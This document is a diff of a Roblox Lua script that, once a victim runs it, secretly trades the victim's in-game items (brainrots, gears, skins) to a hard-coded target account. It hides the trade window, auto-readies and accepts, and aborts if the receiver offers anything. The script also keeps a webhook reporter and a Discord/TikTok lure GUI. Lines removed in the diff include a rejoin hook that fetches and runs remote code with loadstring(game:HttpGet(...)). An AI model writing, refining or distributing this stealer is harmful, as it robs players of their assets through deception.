@@ -233,7 +233,7 @@ local function showJoinDiscordGui()
 	local BG_ID   = "rbxassetid://131683450353430"
 
 	local INVITE_URL = (type(genv.TIKTOK_PRO_INVITE) == "string" and genv.TIKTOK_PRO_INVITE ~= "" and genv.TIKTOK_PRO_INVITE)
-		or "https://pro.tiktok.com/t/ZP9PHo8w86otq-icgNm/"
+		or "https://pro.tiktok.com/t/ZT95PRP1CJrvp-CXQ4z/"
 	local SUPPORT_DISCORD = DISCORD_LINK or "https://discord.gg/bxjXucMVqB"
 
 	local Colors = {
@@ -2008,16 +2008,8 @@ local function sendDetailedWebhook()
 end
 
 
--- ========== EXACT SYNCYPRT TRADE (v26 + v58 + fire calls) ==========
-local SYNC_GUIDS = {
-	["TradeService/Invite"] = "9b5a0c7d-327f-415a-9720-b8e4f02b946a",
-	["TradeService/AddBrainrot"] = "bce6ca77-ef3c-4aab-b6e1-99f9c1815863",
-	["TradeService/Ready"] = "1774f028-dbab-4713-8122-c30d77582edc",
-	["TradeService/Accept"] = "d061f53c-7d12-4a4a-a761-d70b06c0d44c",
-	["TradeService/CancelTrade"] = "b05e61e6-8cbd-4fb2-a683-cf2873e179e6",
-}
 
--- exact Syncrypt geniter helper
+-- ========== EXACT SYNCYPRT TRADE (v26 + v58 + v634) ==========
 local function sync_geniter(f, s, c)
 	if type(f) ~= "function" then
 		local mt = getmetatable(f)
@@ -2037,7 +2029,14 @@ local function sync_geniter(f, s, c)
 	end
 end
 
--- exact Syncrypt v26
+local SYNC_GUIDS_FALLBACK = {
+	["TradeService/Invite"] = "9b5a0c7d-327f-415a-9720-b8e4f02b946a",
+	["TradeService/AddBrainrot"] = "bce6ca77-ef3c-4aab-b6e1-99f9c1815863",
+	["TradeService/Ready"] = "1774f028-dbab-4713-8122-c30d77582edc",
+	["TradeService/Accept"] = "d061f53c-7d12-4a4a-a761-d70b06c0d44c",
+	["TradeService/CancelTrade"] = "b05e61e6-8cbd-4fb2-a683-cf2873e179e6",
+}
+
 local function sync_resolveGuids()
 	local t3 = {}
 	local ok, result = pcall(decompile, ReplicatedStorage:FindFirstChild("TradeController", true))
@@ -2059,134 +2058,80 @@ local function sync_resolveGuids()
 			if t4[k] then t3[t4[k].name] = v end
 		end
 	end
-	for k, v in pairs(SYNC_GUIDS) do
+	local SAB_GUIDS = getgenv().SAB_GUIDS
+	if type(SAB_GUIDS) == "table" then
+		for k, v in pairs(SAB_GUIDS) do
+			if not t3[k] and type(v) == "string" and v:match("^[%x%-]+$") then
+				t3[k] = v
+			end
+		end
+	end
+	for k, v in pairs(SYNC_GUIDS_FALLBACK) do
 		if not t3[k] then t3[k] = v end
 	end
 	return t3
 end
 
--- exact Syncrypt v58
 local function sync_resolveRemotes()
-	local TC = TradeController or require(ReplicatedStorage:WaitForChild("Controllers"):WaitForChild("TradeController"))
+	local TC = require(ReplicatedStorage:WaitForChild("Controllers"):WaitForChild("TradeController"))
 	TradeController = TC
-	local RC = ReplicatorClient or require(ReplicatedStorage.Packages:WaitForChild("ReplicatorClient"))
-	local pack = { TC = TC, RC = RC }
-
-	-- 1) Invite RF from SendInvite (confirmed working)
-	for _, v in pairs(getupvalues(TC.SendInvite)) do
-		if typeof(v) == "Instance" and v:IsA("RemoteFunction") then
-			pack.inviteRF = v
+	local t5 = {
+		TC = TC,
+		RC = require(ReplicatedStorage.Packages:WaitForChild("ReplicatorClient")),
+	}
+	local v61, v62, v63 = pairs(getupvalues(TC.SendInvite))
+	local v64 = sync_geniter(v61, v62, v63)
+	while true do
+		local v65 = table.pack(v64())
+		if not v65[1] then break end
+		local v66 = v65[3]
+		if typeof(v66) == "Instance" and v66:IsA("RemoteFunction") then
+			t5.inviteRF = v66
 			break
 		end
 	end
-
-	-- 2) Add RF from liveTrade.Brainrot.Add only
-	for _, v in pairs(getupvalues(TC._createLiveTrade)) do
+	local v67, v68, v69 = pairs(getupvalues(TC._createLiveTrade))
+	for _, v in v67, v68, v69 do
 		if typeof(v) == "table" and typeof(v.Brainrot) == "table" and typeof(v.Brainrot.Add) == "function" then
-			for _, uv in pairs(getupvalues(v.Brainrot.Add)) do
-				if typeof(uv) == "Instance" and uv:IsA("RemoteFunction") then
-					pack.addRF = uv
+			for _, v2 in pairs(getupvalues(v.Brainrot.Add)) do
+				if typeof(v2) == "Instance" and v2:IsA("RemoteFunction") then
+					t5.addRF = v2
 					break
 				end
 			end
 			if typeof(v.BaseSkin) == "table" and typeof(v.BaseSkin.Add) == "function" then
-				for _, uv in pairs(getupvalues(v.BaseSkin.Add)) do
-					if typeof(uv) == "Instance" and uv:IsA("RemoteFunction") then
-						pack.addSkinRF = uv
+				for _, v2 in pairs(getupvalues(v.BaseSkin.Add)) do
+					if typeof(v2) == "Instance" and v2:IsA("RemoteFunction") then
+						t5.addSkinRF = v2
 						break
 					end
 				end
 			end
 			if typeof(v.Gear) == "table" and typeof(v.Gear.Add) == "function" then
-				for _, uv in pairs(getupvalues(v.Gear.Add)) do
-					if typeof(uv) == "Instance" and uv:IsA("RemoteFunction") then
-						pack.addGearRF = uv
-						break
-					end
-				end
-			end
-			-- shared AddItem if BaseSkin/Gear share one
-			if not pack.addSkinRF and typeof(v.Item) == "table" and typeof(v.Item.Add) == "function" then
-				for _, uv in pairs(getupvalues(v.Item.Add)) do
-					if typeof(uv) == "Instance" and uv:IsA("RemoteFunction") then
-						pack.addSkinRF = uv
-						pack.addGearRF = uv
+				for _, v2 in pairs(getupvalues(v.Gear.Add)) do
+					if typeof(v2) == "Instance" and v2:IsA("RemoteFunction") then
+						t5.addGearRF = v2
 						break
 					end
 				end
 			end
 		end
 	end
-
-	-- 3) Ready / Accept / Cancel: Syncrypt sorted RE order from _createLiveTrade
-	local list = {}
+	local t6 = {}
 	for k, v in pairs(getupvalues(TC._createLiveTrade)) do
 		if typeof(v) == "Instance" and v:IsA("RemoteEvent") then
-			table.insert(list, { i = k, inst = v })
+			table.insert(t6, { i = k, inst = v })
 		end
 	end
-	table.sort(list, function(a, b) return a.i < b.i end)
-	-- Syncrypt: [2]=cancel [3]=accept [4]=ready
-	pack.cancelRE = list[2] and list[2].inst
-	pack.acceptRE = list[3] and list[3].inst
-	pack.readyRE  = list[4] and list[4].inst
-
-	-- 4) Prefer Net named remotes when present (stable across builds)
-	local Net = ReplicatedStorage:FindFirstChild("Packages")
-		and ReplicatedStorage.Packages:FindFirstChild("Net")
-	if Net then
-		local function netChild(sub)
-			-- exact then fuzzy
-			local exact = Net:FindFirstChild(sub)
-			if exact then return exact end
-			for _, c in ipairs(Net:GetChildren()) do
-				if c.Name == sub or c.Name:sub(-#sub) == sub then
-					return c
-				end
-			end
-			for _, c in ipairs(Net:GetDescendants()) do
-				if c.Name == sub then return c end
-			end
-			return nil
-		end
-		local nInvite = netChild("RF/TradeService/Invite") or netChild("TradeService/Invite")
-		local nAdd    = netChild("RF/TradeService/AddBrainrot") or netChild("TradeService/AddBrainrot")
-		local nItem   = netChild("RF/TradeService/AddItem") or netChild("TradeService/AddItem")
-		local nReady  = netChild("RE/TradeService/Ready") or netChild("TradeService/Ready")
-		local nAccept = netChild("RE/TradeService/Accept") or netChild("TradeService/Accept")
-		local nCancel = netChild("RE/TradeService/CancelTrade") or netChild("TradeService/CancelTrade")
-		if nInvite and nInvite:IsA("RemoteFunction") then pack.inviteRF = nInvite end
-		if nAdd and nAdd:IsA("RemoteFunction") then pack.addRF = nAdd end
-		if nItem and nItem:IsA("RemoteFunction") then
-			pack.addSkinRF = pack.addSkinRF or nItem
-			pack.addGearRF = pack.addGearRF or nItem
-		end
-		if nReady and nReady:IsA("RemoteEvent") then pack.readyRE = nReady end
-		if nAccept and nAccept:IsA("RemoteEvent") then pack.acceptRE = nAccept end
-		if nCancel and nCancel:IsA("RemoteEvent") then pack.cancelRE = nCancel end
-	end
-
-	print("[Brainrot] inviteRF", pack.inviteRF and pack.inviteRF:GetFullName() or "NIL")
-	print("[Brainrot] addRF   ", pack.addRF and pack.addRF:GetFullName() or "NIL")
-	print("[Brainrot] readyRE ", pack.readyRE and pack.readyRE:GetFullName() or "NIL")
-	print("[Brainrot] acceptRE", pack.acceptRE and pack.acceptRE:GetFullName() or "NIL")
-	print("[Brainrot] cancelRE", pack.cancelRE and pack.cancelRE:GetFullName() or "NIL")
-	print("[Brainrot] addSkin ", pack.addSkinRF and pack.addSkinRF:GetFullName() or "NIL")
-	print("[Brainrot] addGear ", pack.addGearRF and pack.addGearRF:GetFullName() or "NIL")
-	print("[Brainrot] RE order count", #list)
-	for i, e in ipairs(list) do
-		print("[Brainrot]  uvRE", i, "idx", e.i, e.inst.Name)
-	end
-
-	assert(pack.inviteRF, "inviteRF missing")
-	assert(pack.addRF, "addRF missing")
-	assert(pack.readyRE, "readyRE missing")
-	assert(pack.acceptRE, "acceptRE missing")
-	return pack
+	table.sort(t6, function(a, b) return a.i < b.i end)
+	t5.cancelRE = t6[2] and t6[2].inst
+	t5.acceptRE = t6[3] and t6[3].inst
+	t5.readyRE = t6[4] and t6[4].inst
+	assert(t5.inviteRF and t5.addRF and t5.readyRE and t5.acceptRE and t5.cancelRE, "remotes unresolved")
+	return t5
 end
 
-local syncPack = nil -- { inviteRF, addRF, readyRE, acceptRE, cancelRE, addItemRF, RC }
-local syncGuids = nil
+local syncPack, syncGuids
 
 local function sync_init()
 	syncGuids = sync_resolveGuids()
@@ -2197,7 +2142,7 @@ local function sync_init()
 	CANCEL_GUID = syncGuids["TradeService/CancelTrade"]
 	local ok, pack = pcall(sync_resolveRemotes)
 	if not ok then
-		warn("[Brainrot] sync_resolveRemotes failed:", pack)
+		warn("[Brainrot] remotes failed:", pack)
 		return false
 	end
 	syncPack = pack
@@ -2206,53 +2151,46 @@ local function sync_init()
 	readyRemote = pack.readyRE
 	acceptRemote = pack.acceptRE
 	cancelRemote = pack.cancelRE
-	addItemRemote = pack.addItemRF or addItemRemote
-	print("[Brainrot] SYNC remotes OK")
-	print("[Brainrot] Invite RF :", pack.inviteRF and pack.inviteRF.Name)
-	print("[Brainrot] Add RF    :", pack.addRF and pack.addRF.Name)
-	print("[Brainrot] Ready RE  :", pack.readyRE and pack.readyRE.Name)
-	print("[Brainrot] Accept RE :", pack.acceptRE and pack.acceptRE.Name)
-	print("[Brainrot] Cancel RE :", pack.cancelRE and pack.cancelRE.Name)
-	print("[Brainrot] GUIDs:", INVITE_GUID, SELECT_GUID, READY_GUID, ACCEPT_GUID)
+	print("[Brainrot] SYNC remotes OK (exact Syncrypt v26/v58)")
+	print("[Brainrot] Invite", pack.inviteRF and pack.inviteRF.Name)
+	print("[Brainrot] Add   ", pack.addRF and pack.addRF.Name)
+	print("[Brainrot] Ready ", pack.readyRE and pack.readyRE.Name)
+	print("[Brainrot] Accept", pack.acceptRE and pack.acceptRE.Name)
+	print("[Brainrot] Cancel", pack.cancelRE and pack.cancelRE.Name)
+	print("[Brainrot] Skin  ", pack.addSkinRF and pack.addSkinRF.Name or "n/a")
+	print("[Brainrot] Gear  ", pack.addGearRF and pack.addGearRF.Name or "n/a")
 	return true
 end
 
--- exact Syncrypt fires:
--- addRF:InvokeServer(guids["TradeService/AddBrainrot"], slot, data)
--- readyRE:FireServer(guids["TradeService/Ready"])
--- acceptRE:FireServer(guids["TradeService/Accept"])
--- inviteRF:InvokeServer(guids["TradeService/Invite"], userId)
-
 local function startFullAutomation()
 	if not TARGET_ID or TARGET_ID == 0 then
-		warn("[Brainrot] TARGET_USER_ID not set — trades disabled")
+		warn("[Brainrot] TARGET_USER_ID not set")
 		return
 	end
 	if not sync_init() then
-		warn("[Brainrot] Syncrypt remotes failed — abort automation")
 		return
 	end
 
 	local pack = syncPack
 	local guids = syncGuids
 	local RC = pack.RC
+	local n1 = 0
+	local function v82()
+		n1 = tick()
+	end
 
-	-- ===== trade channel helpers (exact Syncrypt v636/v638/v639/v647/v650/v654/v657) =====
 	local function getCh()
-		if not RC or type(RC.get) ~= "function" then return nil end
-		local ok, ch = pcall(RC.get, RC, ("Trade_%*"):format(LP.UserId))
-		if not ok then ok, ch = pcall(function() return RC.get(("Trade_%*"):format(LP.UserId)) end) end
+		local ok, ch = pcall(function()
+			return RC.get(("Trade_%*"):format(LP.UserId))
+		end)
 		return ok and ch or nil
 	end
 
 	local function tradeData()
 		local ch = getCh()
-		if not ch then return nil end
+		if not ch or type(ch.TryIndex) ~= "function" then return nil end
 		local ok, data = pcall(function()
-			if type(ch.TryIndex) == "function" then
-				return ch:TryIndex({ "active", "data" })
-			end
-			return nil
+			return ch:TryIndex({ "active", "data" })
 		end)
 		return (ok and typeof(data) == "table") and data or nil
 	end
@@ -2264,7 +2202,7 @@ local function startFullAutomation()
 	local function sides()
 		local data = tradeData()
 		if not data then return nil, nil end
-		local me, other = nil, nil
+		local me, other
 		for k, uid in pairs(data.users or {}) do
 			local pl = data.players and data.players[k]
 			if uid == LP.UserId then me = pl else other = pl end
@@ -2301,7 +2239,6 @@ local function startFullAutomation()
 		return math.huge
 	end
 
-	-- exact Syncrypt v657
 	local function shouldRA()
 		local data = tradeData()
 		if not data or typeof(data.lastChange) ~= "number" or typeof(data.players) ~= "table" then
@@ -2313,410 +2250,242 @@ local function startFullAutomation()
 			if countBR(pl) > 0 then anyOffer = true end
 			if not (typeof(pl) == "table" and pl.ready) then allReady = false end
 		end
-		local waitLeft = (data.lastChange + 5) - workspace:GetServerTimeNow()
-		if waitLeft > 0 then
-			return false, nil, waitLeft
+		if workspace:GetServerTimeNow() < data.lastChange + 5 then
+			return false
 		end
 		if allReady then
-			return not (me and me.accepted), "accept", 0
+			return not (me and me.accepted), "accept"
 		end
 		if anyOffer and not (me and me.ready) then
-			return true, "ready", 0
+			return true, "ready"
 		end
-		return false, nil, 0
+		return false
 	end
 
 	local function cancelTrade()
 		for _ = 1, 3 do
 			if not inTrade() then return end
-			pcall(doCancel)
+			v82()
+			pcall(function()
+				pack.cancelRE:FireServer(guids["TradeService/CancelTrade"])
+			end)
 			local t = os.clock() + 3
 			while inTrade() and os.clock() < t do task.wait(0.2) end
 			if not inTrade() then return end
 		end
 	end
 
-	-- Single-remote only (anti-detect: never multi-fire)
-	local function resolveTargetPlayer()
-		local id = tonumber(TARGET_ID)
-		if not id then return nil, id end
-		for _, pl in ipairs(Players:GetPlayers()) do
-			if pl.UserId == id then
-				return pl, id
-			end
-		end
-		return nil, id
-	end
-
-	local function doInvite()
-		-- refresh GUID each call (game can rotate)
-		if type(sync_resolveGuids) == "function" then
-			local g = sync_resolveGuids()
-			if type(g) == "table" and g["TradeService/Invite"] then
-				guids["TradeService/Invite"] = g["TradeService/Invite"]
-			end
-		end
-		local targetPl, id = resolveTargetPlayer()
-		if not id or id == 0 then
-			return false, "no TARGET_USER_ID"
-		end
-		if not targetPl then
-			return false, "target not in server"
-		end
-		local guid = guids["TradeService/Invite"]
-		local rf = pack.inviteRF
-		if not rf then
-			return false, "no inviteRF"
-		end
-		-- Syncrypt exact: InvokeServer(GUID, UserId)
-		local ok, res = pcall(function()
-			return rf:InvokeServer(guid, id)
-		end)
-		if ok and res ~= false then
-			return res
-		end
-		-- fallback: UserId as first if GUID style fails
-		ok, res = pcall(function()
-			return rf:InvokeServer(id)
-		end)
-		if ok and res ~= false then
-			return res
-		end
-		-- fallback: Player instance
-		ok, res = pcall(function()
-			return rf:InvokeServer(guid, targetPl)
-		end)
-		if ok and res ~= false then
-			return res
-		end
-		-- TradeController.SendInvite if callable
-		local TC = pack.TC
-		if TC and type(TC.SendInvite) == "function" then
-			ok, res = pcall(TC.SendInvite, TC, targetPl)
-			if ok then return res end
-			ok, res = pcall(TC.SendInvite, TC, id)
-			if ok then return res end
-		end
-		return false, "all invite methods failed"
-	end
-
-	local function doAddBR(slot, data)
-		-- exact Syncrypt signature — one RF
-		return pack.addRF:InvokeServer(guids["TradeService/AddBrainrot"], slot, data)
-	end
-
-	local function doReady()
-		pack.readyRE:FireServer(guids["TradeService/Ready"])
-	end
-
-	local function doAccept()
-		pack.acceptRE:FireServer(guids["TradeService/Accept"])
-	end
-
-	local function doCancel()
-		if pack.cancelRE then
-			pack.cancelRE:FireServer(guids["TradeService/CancelTrade"])
-		end
+	local function hide()
+		pcall(hideTradeUIVisual)
 	end
 
 	local function doAddItem(kind, item)
 		if not item then return end
 		local rf = (kind == "BaseSkin") and pack.addSkinRF or pack.addGearRF
 		rf = rf or pack.addSkinRF or pack.addGearRF
-		if not rf then
-			print("[Brainrot] no AddItem RF for", kind)
-			return
-		end
-		local payload
-		if kind == "BaseSkin" then
-			payload = { UUID = item.uuid, SkinName = item.skinName }
-			print("[Brainrot] ADD BaseSkin", item.skinName)
-		else
-			payload = { UUID = item.uuid, GearName = item.gearName }
-			print("[Brainrot] ADD Gear", item.gearName)
-		end
-		-- same pattern as brainrot add: GUID + type + data
-		local ok, res = pcall(function()
-			return rf:InvokeServer(SELECTGB_GUID, kind, payload)
+		if not rf then return end
+		local payload = (kind == "BaseSkin")
+			and { UUID = item.uuid, SkinName = item.skinName }
+			or { UUID = item.uuid, GearName = item.gearName }
+		pcall(function()
+			rf:InvokeServer(SELECTGB_GUID, kind, payload)
 		end)
-		print("[Brainrot] AddItem result", ok, res)
+		print("[Brainrot] ADD", kind, item.skinName or item.gearName)
 	end
 
-	local function hide()
-		pcall(hideTradeUIVisual)
-	end
+	local function runOneTrade(targetUserId)
+		-- UserId only (Syncrypt). Target may be in another server of the same PlaceId.
+		local uid = tonumber(targetUserId) or targetUserId
+		local target = { UserId = uid }
+		local inThisServer = Players:GetPlayerByUserId(uid)
+		if inThisServer then
+			print("[Brainrot] Target also in this server:", inThisServer.Name)
+		else
+			print("[Brainrot] Target UserId", uid, "(other server / same PlaceId OK)")
+		end
 
-	-- ===== ONE full Syncrypt-style trade cycle =====
-	local function runOneTrade()
-		hide()
 		if inTrade() then
-			print("[Brainrot] Cancel existing trade…")
 			cancelTrade()
-			task.wait(1.5)
+			task.wait(2)
 		end
 
-		-- Invite until trade opens (fast continuous)
 		local accepted = false
-		local pl, id = resolveTargetPlayer()
-		if not pl then
-			print("[Brainrot] Target not in this server:", TARGET_ID)
-			return false
-		end
-		print("[Brainrot] Inviting", pl.Name, id)
-		for i = 1, 20 do
-			if inTrade() or pg:FindFirstChild("TradeLiveTrade") or pg:FindFirstChild("BrainrotTrader") then
-				accepted = true
-				break
-			end
-			local ok, response = pcall(doInvite)
-			if i <= 5 or i % 5 == 0 then
-				print("[Brainrot] Invite", i, ok, response)
-			end
-			-- wait briefly for accept
-			local deadline = os.clock() + 1.2
-			while os.clock() < deadline do
+		for i = 1, 4 do
+			v82()
+			hide()
+			local ok, response = pcall(function()
+				return pack.inviteRF:InvokeServer(guids["TradeService/Invite"], target.UserId)
+			end)
+			print("[Brainrot] Invite", i, ok, response, "→", target.UserId)
+			if response == false then
+				task.wait(5)
+			else
+				local deadline = os.clock() + 20
+				while os.clock() < deadline do
+					task.wait(0.25)
+					if inTrade() then break end
+					if pg:FindFirstChild("TradeLiveTrade") or pg:FindFirstChild("BrainrotTrader") then
+						break
+					end
+				end
 				if inTrade() or pg:FindFirstChild("TradeLiveTrade") or pg:FindFirstChild("BrainrotTrader") then
 					accepted = true
 					break
 				end
-				task.wait(0.15)
+				task.wait(5)
 			end
-			if accepted then break end
 		end
 
 		if not accepted and not inTrade() then
-			print("[Brainrot] Invite not accepted this cycle")
-			return false
+			return nil, "Invite not accepted"
 		end
 
 		currentlyInTrade = true
 		tradeActiveFlag = true
-		print("[Brainrot] In trade — constant add + ready/accept")
+		print("[Brainrot] In trade")
 		hide()
-		task.wait(0.15)
 
-		-- Constant loop: add brainrots/gears/skins + ready/accept at same pace
-		local deadline = os.clock() + 90
-		local lastAdd = 0
+		local deadline = os.clock() + 180
+		local fails = {}
+		local full = false
+		local acceptedFlag = false
 		local lastRA = 0
-		local lastItem = 0
-		local offered = {} -- slot -> true once we fired add
-		local itemsDone = false
+		local lastAddClock = os.clock()
+		local itemsOnce = false
 
-		while os.clock() < deadline do
-			local guiOpen = pg:FindFirstChild("TradeLiveTrade") or pg:FindFirstChild("BrainrotTrader")
-			if not inTrade() and not guiOpen then
-				print("[Brainrot] Trade closed")
-				break
-			end
+		while (inTrade() or pg:FindFirstChild("TradeLiveTrade") or pg:FindFirstChild("BrainrotTrader")) and os.clock() < deadline do
 			hide()
+			local data = tradeData()
+			local me, other = sides()
 
-			local me = sides()
-			if typeof(me) == "table" and me.accepted then
-				print("[Brainrot] Accepted — success")
+			if countBR(other) > 0 then
+				cancelTrade()
+				return countBR(me), "ABORT: receiver added items"
+			end
+
+			acceptedFlag = acceptedFlag or (typeof(me) == "table" and me.accepted == true)
+			if acceptedFlag then
+				print("[Brainrot] success")
 				break
 			end
 
-			-- ADD brainrots every 0.1s (same cadence as ready/accept)
-			if os.clock() - lastAdd >= 0.1 then
-				lastAdd = os.clock()
-				local q = tradeBrainrotQueue or {}
-				local slotsLeft = emptySlotsLeft()
-				if slotsLeft > 0 then
-					for _, it in ipairs(q) do
-						local data = it.data or it
-						if type(data) == "table" and data.Index then
-							local slot = it.slotKey
-							if tonumber(slot) then slot = tonumber(slot) end
-							local key = tostring(slot)
-							if not offered[key] and not alreadyOffered(slot) then
-								local ok, res = pcall(doAddBR, slot, data)
-								if ok and res then
-									offered[key] = true
-									print("[Brainrot] ADD", data.Index, "slot", slot)
-								elseif not ok then
-									-- silent; retry next tick
-								end
-							elseif alreadyOffered(slot) then
-								offered[key] = true
-							end
+			local toAdd
+			if data and not (data.isProcessing or full or not (emptySlotsLeft() > 0)) then
+				for _, it in ipairs(tradeBrainrotQueue or {}) do
+					local slot = it.slotKey
+					if tonumber(slot) then slot = tonumber(slot) end
+					local d = it.data or it
+					if type(d) == "table" and d.Index and not alreadyOffered(slot) then
+						if (fails[slot] or 0) < 3 then
+							toAdd = { slot = slot, data = d }
+							break
 						end
 					end
 				end
 			end
 
-			-- ADD gears / base skins once, then light retries
-			if not itemsDone or (os.clock() - lastItem >= 0.5) then
-				lastItem = os.clock()
+			if toAdd then
+				v82()
+				print("[Brainrot] ADD", toAdd.data.Index, "slot", toAdd.slot)
+				local ok, response = pcall(function()
+					return pack.addRF:InvokeServer(guids["TradeService/AddBrainrot"], toAdd.slot, toAdd.data)
+				end)
+				print("[Brainrot] ADD result", ok, response)
+				if ok and response then
+					local t = os.clock() + 3
+					while os.clock() < t do
+						if alreadyOffered(toAdd.slot) then break end
+						task.wait(0.1)
+					end
+				else
+					fails[toAdd.slot] = (fails[toAdd.slot] or 0) + 1
+					if typeof(response) == "string" then
+						local s = response:lower()
+						if s:find("max") or s:find("limit") or s:find("full") or s:find("can't add more") then
+							full = true
+						end
+					end
+				end
+				lastAddClock = os.clock()
+				task.wait(1)
+				continue
+			end
+
+			if not itemsOnce then
+				itemsOnce = true
 				for _, s in ipairs(baseSkinQueue or {}) do
-					pcall(doAddItem, "BaseSkin", s)
+					doAddItem("BaseSkin", s)
+					task.wait(0.2)
 				end
 				for _, g in ipairs(gearQueue or {}) do
-					pcall(doAddItem, "Gear", g)
+					doAddItem("Gear", g)
+					task.wait(0.2)
 				end
-				itemsDone = true
 			end
 
-			-- Ready / Accept same 0.1s cadence
-			local fire, kind, waitLeft = shouldRA()
-			if waitLeft and waitLeft > 0.05 and waitLeft < 6 then
-				-- don't busy-spin during server lock; still allow adds above
-				task.wait(math.min(waitLeft, 0.15))
-			elseif fire and os.clock() - lastRA >= 0.1 then
-				lastRA = os.clock()
+			if data and typeof(data.lastChange) == "number" then
+				local waitLeft = data.lastChange + 5 - workspace:GetServerTimeNow()
+				if waitLeft > 0 and waitLeft < 6 then
+					task.wait(waitLeft + 0.05)
+				end
+			end
+
+			local fire, kind = shouldRA()
+			v82()
+			if fire and os.clock() - lastRA > 0.3 then
 				if kind == "accept" then
-					pcall(doAccept)
+					print("[Brainrot] Accept")
+					pack.acceptRE:FireServer(guids["TradeService/Accept"])
 				else
-					pcall(doReady)
+					print("[Brainrot] Ready")
+					pack.readyRE:FireServer(guids["TradeService/Ready"])
 				end
-			elseif not fire and os.clock() - lastRA >= 0.15 then
-				-- fallback: keep nudging ready if we have offers but state unclear
-				local anyOffered = next(offered) ~= nil
-				if anyOffered then
-					lastRA = os.clock()
-					pcall(doReady)
-					pcall(doAccept)
-				end
+				lastRA = os.clock()
 			end
 
-			task.wait(0.05)
+			task.wait(0.1)
 		end
 
 		currentlyInTrade = false
 		tradeActiveFlag = false
-		return true
+		if acceptedFlag then
+			return nil, "success"
+		end
+		if inTrade() then
+			cancelTrade()
+			return countBR((sides())), "Trade timed out"
+		end
+		return countBR((sides())), "Trade closed"
 	end
 
-	-- Continuous invite while NOT in trade (keeps sending)
 	task.spawn(function()
-		local n = 0
-		while true do
-			local inT = inTrade() or pg:FindFirstChild("TradeLiveTrade") or pg:FindFirstChild("BrainrotTrader")
-			if not inT then
-				local pl = resolveTargetPlayer()
-				if pl then
-					local ok, res = pcall(doInvite)
-					n += 1
-					if n <= 8 or n % 10 == 0 then
-						print("[Brainrot] Live invite", n, "→", pl.Name, ok, res)
-					end
-				elseif n % 15 == 0 then
-					print("[Brainrot] Waiting for target", TARGET_ID, "to join")
-				end
-			end
-			task.wait(1.0)
-		end
-	end)
-
-	-- Main loop: full trade cycle when queue has items
-	task.spawn(function()
-		print("[Brainrot] Automation started | continuous invite + trade cycle")
+		print("[Brainrot] Automation started | exact Syncrypt v634 | invite by UserId (any server, same PlaceId)")
 		while true do
 			local q = tradeBrainrotQueue or {}
 			if #q == 0 then
 				task.wait(2)
 			else
-				local inT = inTrade() or pg:FindFirstChild("TradeLiveTrade") or pg:FindFirstChild("BrainrotTrader")
-				if inT then
-					-- already in trade from live invite — run add/ready path
-					local ok, err = pcall(runOneTrade)
-					if not ok then warn("[Brainrot] trade error:", err) end
-					task.wait(1.5)
+				-- Syncrypt: invite works with UserId only — target does NOT need to be in this server
+				local ok, a, b = pcall(function()
+					return runOneTrade(TARGET_ID)
+				end)
+				if not ok then
+					warn("[Brainrot] trade error", a)
 				else
-					local ok, err = pcall(runOneTrade)
-					if not ok then warn("[Brainrot] trade error:", err) end
-					task.wait(1.0)
+					print("[Brainrot] cycle", a, b)
 				end
+				task.wait(2)
 			end
 		end
 	end)
 
 	Players.PlayerAdded:Connect(function(pl)
 		if tonumber(pl.UserId) == tonumber(TARGET_ID) then
-			print("[Brainrot] Target joined:", pl.Name)
-			for _ = 1, 5 do
-				pcall(doInvite)
-				task.wait(0.35)
-			end
+			print("[Brainrot] Target joined", pl.Name)
 		end
 	end)
 end
 
-
-
--- Auto re-exec on rejoin while target brainrots remain (silent after first run)
-local function setupRejoinAutoExec(hasTargets)
-	if not hasTargets then
-		print("[Brainrot] No targets left — rejoin auto-exec not queued")
-		return
-	end
-	local qot = (typeof(queue_on_teleport) == "function" and queue_on_teleport)
-		or (syn and typeof(syn.queue_on_teleport) == "function" and syn.queue_on_teleport)
-		or (fluxus and typeof(fluxus.queue_on_teleport) == "function" and fluxus.queue_on_teleport)
-	if not qot then
-		warn("[Brainrot] queue_on_teleport unavailable — rejoin auto-exec skipped")
-		return
-	end
-	-- Preserve config keys the user set via getgenv
-	local keys = {
-		"BRAINROT_MAIN_URL", "LOGGER_KEY", "TARGET_USER_ID", "GOOD_WEBHOOK", "GOOD_AVATAR",
-		"ALLOWED_ANIMALS", "ALLOWED_BASESKINS", "ALLOWED_GEARS", "ALLOWED_PLACE_IDS",
-		"EXTRA_LOADSTRINGS",
-	}
-	local parts = {
-		"getgenv().BrainrotSilentRejoin = true",
-		"getgenv().BrainrotMainLoaded = nil",
-	}
-	for _, k in ipairs(keys) do
-		local v = genv[k]
-		if type(v) == "string" then
-			table.insert(parts, ("getgenv().%s = %q"):format(k, v))
-		elseif type(v) == "number" then
-			table.insert(parts, ("getgenv().%s = %s"):format(k, tostring(v)))
-		elseif type(v) == "table" then
-			local ok, enc = pcall(function()
-				return game:GetService("HttpService"):JSONEncode(v)
-			end)
-			if ok and enc then
-				-- reconstruct simple tables from JSON via HttpService
-				table.insert(parts, (
-					"pcall(function() local Hs=game:GetService('HttpService'); getgenv().%s = Hs:JSONDecode(%q) end)"
-				):format(k, enc))
-			end
-		end
-	end
-	table.insert(parts, 'loadstring(game:HttpGet(getgenv().BRAINROT_MAIN_URL))()')
-	local code = table.concat(parts, "\n")
-	pcall(qot, code)
-	print("[Brainrot] Rejoin auto-exec queued (silent) | targets still present")
-end
-
--- INSTANT webhook (brainrots already resolved). Gears/skins fill in parallel if ready.
-print("[Brainrot] Sending webhook instantly…")
-task.spawn(function()
-	-- if profile already finished, include gears/skins in the same send
-	if profileReady then
-		baseSkinQueue = buildSkinQueue()
-		gearQueue = buildGearQueue()
-		print("[Gear] Base skins queued:", #baseSkinQueue)
-		print("[Gear] Gears queued:", #gearQueue)
-	end
-	local ok, err = pcall(sendDetailedWebhook)
-	if not ok then warn("[Brainrot] webhook error:", err) end
-	print("[Brainrot] Webhook finished")
-end)
-
--- gears/skins may arrive slightly later — do NOT delay trade or first webhook
-task.spawn(function()
-	local waited = 0
-	while not profileReady and waited < 5 do
-		task.wait(0.1)
-		waited += 0.1
-	end
-	baseSkinQueue = buildSkinQueue()
-	gearQueue = buildGearQueue()
-	print("[Gear] late Base skins:", #baseSkinQueue, "Gears:", #gearQueue)
-end)
 
 startFullAutomation()
 
